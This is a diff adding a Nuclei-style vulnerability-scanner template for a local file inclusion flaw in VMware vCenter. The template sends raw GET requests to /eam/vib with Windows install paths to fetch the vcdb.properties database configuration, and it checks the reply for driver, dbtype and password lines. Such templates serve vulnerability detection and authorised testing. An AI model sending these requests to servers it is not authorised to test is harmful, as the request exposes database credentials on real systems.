@@ -1,0 +1,42 @@
+id: vmware-vcenter-lfi
+name: VMware vCenter - Local File Inclusion
+author: dwisiswant0
+severity: high
+description: VMware vCenter is vulnerable to local file inclusion.
+tags:
+- vmware
+- lfi
+- vcenter
+- vuln
+- nuclei
+references:
+- https://kb.vmware.com/s/article/7960893
+- https://twitter.com/ptswarm/status/1316016337550938122
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /eam/vib?id={{path}}\vcdb.properties HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  attack: batteringram
+  payloads:
+    path:
+    - C:\ProgramData\VMware\VMware+VirtualCenter
+    - C:\Documents+and+Settings\All+Users\Application+Data\VMware\VMware+VirtualCenter
+    - C:\ProgramData\VMware\vCenterServer\cfg\vmware-vpx
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?m-s:^(driver|dbtype|password(\.encrypted)?)\s=)
+  - type: status
+    status:
+    - 200
